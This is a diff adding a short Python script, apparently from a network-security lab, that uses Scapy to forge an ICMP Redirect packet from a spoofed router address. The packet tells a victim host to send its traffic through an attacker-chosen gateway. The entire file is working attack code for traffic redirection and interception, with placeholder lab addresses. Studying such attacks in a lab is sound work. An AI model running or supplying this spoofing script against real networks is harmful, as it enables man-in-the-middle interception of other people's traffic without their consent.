@@ -1,0 +1,20 @@
+from scapy.all import *
+
+# Victim host
+victim = "<lab:ip_3274>"
+
+# Router telling host to use this better gateway
+new_gateway = "<lab:ip_3273>"
+
+# Original packet that triggered redirect (must embed IP+ICMP)
+inner_ip = IP(src=victim, dst="<lab:ip_0385>")
+inner_icmp = ICMP(type=8)  # Echo Request
+
+# ICMP Redirect outer packet
+redirect_pkt = IP(src="<lab:ip_3275>", dst=victim) / \
+               ICMP(type=5, code=1, gw=new_gateway) / \
+               inner_ip / inner_icmp
+
+send(redirect_pkt)
+print("ICMP Redirect packet sent.")
+
